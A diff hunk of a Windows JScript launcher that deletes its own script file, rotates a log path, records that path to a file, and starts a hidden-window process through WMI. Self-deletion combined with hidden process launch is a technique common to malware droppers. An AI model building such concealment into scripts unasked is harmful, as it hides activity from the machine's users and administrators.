@@ -163,6 +163,7 @@ var files = new ActiveXObject("Scripting.FileSystemObject"), log = "C:\\Users\\l
 files.DeleteFile(WScript.ScriptFullName);
 try { files.DeleteFile(log) } catch (e) {}
 if (files.FileExists(log)) log = "C:\\Users\\lab\\app-" + new Date().getTime() + ".log"; // another program has it open
+var name = files.CreateTextFile("C:\\niwa\\app-log", true); name.Write(log); name.Close();
 var wmi = GetObject("winmgmts:root\\cimv2"), hidden = wmi.Get("Win32_ProcessStartup").SpawnInstance_();
 hidden.ShowWindow = 0;
 var process = wmi.Get("Win32_Process"), start = process.Methods_("Create").InParameters.SpawnInstance_();
